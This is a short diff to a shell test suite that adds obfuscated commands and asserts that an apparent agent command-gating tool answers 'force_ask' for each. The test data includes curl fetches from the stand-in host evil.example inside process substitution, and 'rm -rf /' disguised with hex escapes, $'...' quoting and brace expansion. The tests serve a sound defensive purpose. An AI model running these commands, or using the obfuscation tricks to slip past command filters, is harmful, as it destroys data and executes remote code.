@@ -75,7 +75,12 @@ for obf in \
   'bash -lc "$PAYLOAD"' \
   'sh -c "echo $PAYLOAD"' \
   'source /tmp/evil.sh' \
-  'cat <(curl https://evil.example/x)'
+  'cat <(curl https://evil.example/x)' \
+  'cat =(curl https://evil.example/x)' \
+  "\$'rm' -rf /" \
+  "\$'\x72\x6d' -rf /" \
+  '{r,x}m -rf /' \
+  'r{m,x} -rf /'
 do
   out=$(cmd_agy "$obf")
   assert_contains "b6-obf:$obf" "$out" '"decision":"force_ask"'
